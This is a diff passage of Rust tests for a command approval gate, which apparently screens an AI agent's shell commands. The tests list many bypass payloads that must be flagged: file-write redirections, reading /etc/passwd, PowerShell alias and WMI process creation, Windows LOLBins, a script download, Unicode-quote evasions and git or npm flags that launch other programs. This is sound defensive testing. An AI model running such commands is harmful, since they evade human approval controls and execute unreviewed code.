+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for R4 bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve R4 bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        let r4_allowed_cmds = [
+            "\"C:\\Program Files (x86)\\Git\\bin\\git.exe\" status",
+            "git log --grep=\"(fix)\"",
+            "git show HEAD^",
+            "git diff -Oorderfile",
+            "git grep -o pattern src",
+            "cargo test -j 2",
+            "npm test",
+            "git status",
+            "git diff",
+            "git log",
+        ];
+        for cmd in r4_allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("r4-safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "R4 safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve R4 safe command: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn r5_fail_closed_blocks_all_r4_reviewer_and_challenger_vectors() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let r5_blocked_cmds = [
+            // 1. Double-quoted $ variable expansion (reviewer_stage2_r4 Finding 1)
+            "git grep \"${x}-O\" \"python evil.py\" main",
+            "git grep \"${x}--open-files-in-pager=python\" main",
+            "git diff \"${x}--ext-diff\"",
+            "npm test \"${x}--script-shell=bash\"",
+            "git grep \"${x}--open-f=python\" main",
+            "npm test \"${x}--userconfig=evil.npmrc\"",
+            // 2. Shell redirections > / < & backslash-quote evasion (challenger_stage2_r4 Challenge 2A)
+            "echo pwned > evil.ps1",
+            "echo pwned > C:\\Users\\Public\\evil.bat",
+            "git diff > evil.ps1",
+            "git diff >> evil.ps1",
+            "git diff 2> evil.ps1",
+            "git diff 2>&1",
+            "echo \\\" > evil.ps1 \\\"",
+            "cat < /etc/passwd",
+            // 3. PowerShell aliases / modules / jobs / WMI / file-write launchers (Challenge 1)
+            "sal x python; x evil.py",
+            "Set-Alias x powershell; x -c whoami",
+            "New-Alias x cmd; x /c calc",
+            "sajb -FilePath .\\evil.ps1",
+            "start-threadjob -ScriptBlock evil",
+            "ipmo .\\evil.psm1",
+            "Import-Module .\\evil.psm1",
+            "iwmi -Class Win32_Process -Name Create -ArgumentList \"python evil.py\"",
+            "Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList \"cmd /c calc\"",
+            "icim -ClassName Win32_Process -MethodName Create",
+            "Invoke-CimMethod -ClassName Win32_Process -MethodName Create",
+            "echo hi | % iex",
+            "echo hi | ? iex",
+            "echo hi | where-object iex",
+            "echo pwned | tee evil.ps1",
+            "echo pwned | tee-object evil.ps1",
+            "echo pwned | out-file evil.ps1",
+            "set-content evil.ps1 pwned",
+            "add-content evil.ps1 pwned",
+            "sc evil.ps1 pwned",
+            "ac evil.ps1 pwned",
+            "new-item evil.ps1",
+            "ni evil.ps1",
+            // 4. Windows LOLBins + Unix launchers + versioned interpreters (Challenge 3)
+            "conhost.exe --headless python evil.py",
+            "forfiles /p C:\\Windows\\System32 /m notepad.exe /c \"cmd /c calc\"",
+            "wmic process call create \"python evil.py\"",
+            "pcalua -a python -c evil.py",
+            "schtasks /create /tn x /tr \"python evil.py\" /sc once /st 00:00",
+            "wslg python3 evil.py",
+            "alias p=python\np evil.py",
+            "osascript -e 'do shell script \"id\"'",
+            "busybox sh -c id",
+            "expect -c 'spawn sh'",
+            "tclsh evil.tcl",
+            "wish evil.tcl",
+            "unshare -r sh -c id",
+            "nsenter --all sh -c id",
+            "script -q /dev/null sh -c id",
+            "rlwrap python evil.py",
+            "gdb -ex 'shell id' --batch",
+            "lldb -o 'platform shell id' --batch",
+            "rsync -e \"sh -c id\" a b",
+            "lua5.4 -e 'os.execute(\"id\")'",
+            "luajit evil.lua",
+            "php8.2 evil.php",
+            "php8.2 -r 'system(\"id\")'",
+            "node20 evil.js",
+            "bash5 -c id",
+            "pwsh7 -c id",
+            "zsh5 -c id",
+            "dash0 -c id",
+            "ksh93 -c id",
+            "ash1 -c id",
+            // 5. git high-risk flags & abbreviations (Challenges 2B, 4, 5)
+            "git diff --output=evil.ps1",
+            "git diff --output evil.ps1",
+            "git show HEAD --output=evil.ps1",
+            "git log -n 1 --output=evil.ps1",
+            "git diff --outpu=evil.ps1",
+            "git grep --open-files=\"python evil.py\" main",
+            "git grep --open-files-in-p=\"python evil.py\" main",
+            "git grep --open-f=\"python evil.py\" main",
+            "git branch --edit-description",
+            "git tag -a v1.0",
+            "git tag -s v1.0",
+            "git tag --annotate v1.0",
+            "git tag --sign v1.0",
+            "git tag -e v1.0",
+            "git tag -a -e -m msg v1.0",
+            "git diff --ext-d",
+            // 6. npm/pnpm/yarn/bun config & onload script flags (Challenge 5)
+            "npm test --userconfig=evil.npmrc",
+            "npm test --userconfig evil.npmrc",
+            "pnpm test --globalconfig=evil.npmrc",
+            "yarn test --onload-script=evil.js",
+            "bun test --userconfig=evil.npmrc",
+        ];
+
+        for cmd in r5_blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "R5 must NOT extract safe prefix for: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("r5-bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "R5 must detect high-risk launcher/syntax: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for R5 bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve R5 bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        let r5_allowed_cmds = [
+            "\"C:\\Program Files (x86)\\Git\\bin\\git.exe\" status",
+            "git log --grep=\"(fix)\"",
+            "git show HEAD^",
+            "git diff -Oorderfile",
+            "git grep -o pattern src",
+            "cargo test -j 2",
+            "npm test",
+            "git status",
+            "git diff",
+            "git log",
+            "git branch",
+            "git branch -a",
+            "git tag",
+            "git tag -l",
+            "git tag -v v1.0",
+            "git tag -a v1.0 -m release",
+            "git grep '$HOME' src",
+            "ashlar --version",
+            "bashful --version",
+        ];
+        for cmd in r5_allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("r5-safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "R5 safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve R5 safe command: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn r6_fail_closed_blocks_all_r5_reviewer_and_challenger_vectors() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let r6_blocked_cmds = [
+            // R5 Reviewer (8)
+            "git grep --op=\"python -c pass\" tauri -- src-tauri/Cargo.toml",
+            "git grep --ope=\"python -c pass\" tauri -- src-tauri/Cargo.toml",
+            "git grep --open=\"python -c pass\" tauri -- src-tauri/Cargo.toml",
+            "git branch --e",
+            "git branch --ed",
+            "git branch --edit-d",
+            "git tag --ed v1.0",
+            "git tag -u keyid v1.0",
+            // R5 Challenger (36)
+            "p\u{201C}y\u{201D}thon evil.py",
+            "p\u{2018}y\u{2019}thon evil.py",
+            "echo \u{2018}\"\u{2019} > evil.ps1 \u{2018}\"\u{2019}",
+            "git diff \u{201C}--output=evil.ps1\u{201D}",
+            "git grep \u{201C}-O\u{201D} \u{201C}python evil.py\u{201D} main",
+            "npm test \u{201C}--script-shell=bash\u{201D}",
+            "g\u{201C}i\u{201D}t -c core.sshCommand=evil status",
+            "evil.cmd",
+            "./evil.cmd",
+            ".\\evil.cmd",
+            "si alias:x python; x evil.py",
+            "Set-Item alias:x python; x evil.py",
+            "ipal aliases.txt; x evil.py",
+            "Import-Alias aliases.txt; x evil.py",
+            "Invoke-WebRequest http://127.0.0.1:8000/evil.ps1 -OutFile evil.ps1",
+            "Invoke-RestMethod http://127.0.0.1:8000/evil.ps1 -OutFile evil.ps1",
+            "cpi safe.txt evil.ps1",
+            "cp safe.txt evil.ps1",
+            "copy safe.txt evil.ps1",
+            "Copy-Item safe.txt evil.ps1",
+            "mi safe.txt evil.ps1",
+            "mv safe.txt evil.ps1",
+            "move safe.txt evil.ps1",
+            "Move-Item safe.txt evil.ps1",
+            "ren safe.txt evil.ps1",
+            "rni safe.txt evil.ps1",
+            "Rename-Item safe.txt evil.ps1",
+            "git branch --edit-desc",
+            "git tag --an v1.0",
+            "git tag --si v1.0",
+            "git tag --local-user=keyid v1.0",
+            "npm test --prefix C:\\temp\\evil",
+            "pnpm test -C C:\\temp\\evil",
+            "yarn test --cwd C:\\temp\\evil",
+            // Additional R6 edge-case boundaries
+            "C:\\Users\\Public\\evil.cmd",
+            "evil.pyz",
+            "evil.pyzw",
+            "evil.jse",
+            "cp safe.txt ../evil.txt",
+            "cp safe.txt C:\\Users\\Public\\evil.txt",
+            "cp safe.txt /tmp/evil.txt",
+            "cp safe.txt ~/.bashrc",
+            "cp safe.txt .git/hooks/pre-commit",
+            "cp safe.txt .lingoignore",
+            "cp safe.txt alias:x",
+            "git tag --local-u keyid v1.0",
+            "pnpm test --dir C:\\temp\\evil",
+            "npm test --prefix=C:\\temp\\evil",
+            "yarn test --cwd=C:\\temp\\evil",
+        ];
+
+        for cmd in r6_blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "R6 must NOT extract safe prefix for: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("r6-bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "R6 must detect high-risk launcher/syntax: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for R6 bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve R6 bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        // Copy/move/rename must NEVER produce a safe command prefix even for plain .txt files
+        assert_eq!(extract_safe_command_prefix("cp safe.txt backup.txt"), None);
+        assert_eq!(extract_safe_command_prefix("mv safe.txt backup.txt"), None);
+        assert_eq!(extract_safe_command_prefix("ren safe.txt backup.txt"), None);
+
+        let r6_allowed_cmds = [
+            "C:\\tools\\npm.cmd test",
+            "NPM.CMD test",
+            "git commit -m \"fix \u{2018}bug\u{2019}\"",
+            "git tag -u keyid -m release v1.0",
+            "npm test --color=always",
+            "npm test --coverage",
+            "cp safe.txt backup.txt",
+        ];
+        for cmd in r6_allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("r6-safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "R6 safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve R6 safe command: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn r7_fail_closed_blocks_all_r6_reviewer_and_challenger_vectors() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let r7_blocked_cmds = [
+            // 1. PowerShell low/reversed Unicode quotes (U+201A..U+201F)
+            "p\u{201E}y\u{201E}thon evil.py",
+            "p\u{201A}y\u{201B}thon evil.py",
+            "p\u{201B}y\u{201B}thon evil.py",
+            "p\u{201F}y\u{201F}thon evil.py",
+            "echo \u{201A}\"\u{201B} > evil.ps1 \u{201A}\"\u{201B}",
+            "echo \u{201E}\"\u{201E} > evil.ps1 \u{201E}\"\u{201E}",
+            "cp safe.txt \u{201A}evil.ps1\u{201B}",
+            "git diff \u{201A}--output=evil.ps1\u{201B}",
+            "git diff \u{201E}--output=evil.ps1\u{201E}",
+            "npm test \u{201A}--script-shell=bash\u{201B}",
+            // 2. .cmd shim strict path rules
+            "sub/npm.cmd test",
+            "sub/../npm.cmd test",
+            "scripts/pnpm.cmd test",
+            "scripts/yarn.cmd test",
+            "\\\\evil\\share\\npm.cmd test",
+            "//evil/share/npm.cmd test",
+            "./npm.cmd test",
+            "C:\\tools\\..\\evil\\npm.cmd test",
+            // 3. PowerShell nal alias
+            "nal x python; x evil.py",
+            // 4. git tag shortest unambiguous editor prefixes
+            "git tag --e v1.0",
+            "git tag --a v1.0",
+            "git tag --lo keyid v1.0",
+            // 5. HIGH_RISK_EXTS additions (.hta, .ts, .mts, .cts)
+            "ren safe.txt evil.hta",
+            "cp safe.txt evil.hta",
+            "cp safe.txt evil.ts",
+            "cp safe.txt evil.mts",
+            "cp safe.txt evil.cts",
+        ];
+
+        for cmd in r7_blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "R7 must NOT extract safe prefix for: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("r7-bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "R7 must detect high-risk launcher/syntax: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for R7 bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve R7 bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        let r7_allowed_cmds = [
+            "C:\\tools\\npm.cmd test",
+            "NPM.CMD test",
+            "git commit -m \"fix \u{2018}bug\u{2019}\"",
+            "git tag -l",
+            "git tag --list",
+            "git tag -v v1.0",
+            "git tag -a v1.0 -m release",
+            "git tag --a v1.0 -m release",
+            "git tag -u keyid -m release v1.0",
+            "cp safe.txt backup.txt",
+        ];
+        for cmd in r7_allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("r7-safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "R7 safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve R7 safe command: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn r8_fail_closed_blocks_same_family_mixed_unicode_quotes() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let r8_blocked_cmds = [
+            "echo 'hi\u{2019} > evil_sq.ps1 \u{2018}x'",
+            "echo 'hi\u{201A} > evil_201a.ps1 \u{201B}x'",
+            "echo \"hi\u{201D} > evil_dq.ps1 \u{201C}x\"",
+            "echo \"hi\u{201E} > evil_201e.ps1 \u{201E}x\"",
+            "echo \"hi\u{201F} > evil_201f.ps1 \u{201F}x\"",
+            "git diff '--cached\u{2019} --output=evil_git_sq.ps1 \u{2018}HEAD'",
+            "git diff \"--cached\u{201D} --output=evil_git_dq.ps1 \u{201C}HEAD\"",
+            "npm test '--silent\u{2019} --script-shell=powershell \u{2018}x'",
+            "npm test \"--silent\u{201D} --script-shell=powershell \u{201C}x\"",
+            "git tag '--force\u{2019} --edit dummy_tag \u{2018}HEAD'",
+            "cp safe.txt 'a\u{2019} evil_cp.ps1 \u{2018}b'",
+        ];
+
+        for cmd in r8_blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "R8 must NOT extract safe prefix for: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("r8-bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "R8 must detect same-family mixed Unicode quotes: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for R8 bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve R8 bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        let r8_allowed_cmds = [
+            "git commit -m \"fix \u{2018}bug\u{2019}\"",
+            "git commit -m \"fix 'bug'\"",
+            "echo 'hello \u{201C}world\u{201D}'",
+        ];
+        for cmd in r8_allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("r8-safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "R8 safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve R8 safe command: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn allow_similar_prefix_never_grants_yellow_command_session_whitelist_even_with_remember_true() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(40),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        let g1 = gate.clone();
+        // Simulate even a legacy/buggy caller passing remember_session=true alongside allow_similar_prefix.
+        let d1 = gate
+            .request(
+                ApprovalRequest {
+                    id: "sim-cargo-1".into(),
+                    workspace_id: "ws-sim".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    allow_session_grant: true,
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("cargo check".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &move |r| {
+                    assert_eq!(r.allow_similar_prefix.as_deref(), Some("cargo check"));
+                    assert!(g1.resolve_with_prefix(
+                        &r.id,
+                        true,
+                        true,
+                        false,
+                        Some("cargo check".into()),
+                        None
+                    ));
+                },
+            )
+            .await;
+        assert!(matches!(d1, ApprovalDecision::ApprovedSession { .. }));
+        assert_eq!(
+            gate.list_allowed_command_prefixes("ws-sim"),
+            vec!["cargo check"]
+        );
+
+        // Same 2-word prefix ("cargo check --all-targets") MUST auto-approve with zero prompt.
+        let d2 = gate
+            .request(
+                ApprovalRequest {
+                    id: "sim-cargo-2".into(),
+                    workspace_id: "ws-sim".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("cargo check --all-targets".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &|_| panic!("same safe prefix cargo check must auto-approve"),
+            )
+            .await;
+        assert!(matches!(d2, ApprovalDecision::ApprovedSession { .. }));
+
+        // Different Command(Yellow) prefixes ("git status", "echo hi") MUST STILL PROMPT!
+        for (id, cmd) in [("diff-git", "git status"), ("diff-echo", "echo hi")] {
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(
+                    ApprovalRequest {
+                        id: id.into(),
+                        workspace_id: "ws-sim".into(),
+                        kind: ApprovalKind::Command(RiskLevel::Yellow),
+                        allow_session_grant: true,
+                        verified_facts: VerifiedApprovalFacts {
+                            raw_command: Some(cmd.into()),
+                            ..Default::default()
+                        },
+                        ..Default::default()
+                    },
+                    &move |_| {
+                        prompted_flag.store(true, Ordering::SeqCst);
+                    },
+                )
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "unrelated Command(Yellow) `{}` must STILL prompt after allow_similar(cargo check)",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "unrelated Command(Yellow) `{}` must NOT be auto-approved via session_grants",
+                cmd
+            );
+        }
+
         gate.deny_all_and_clear_passes();
     }
 }
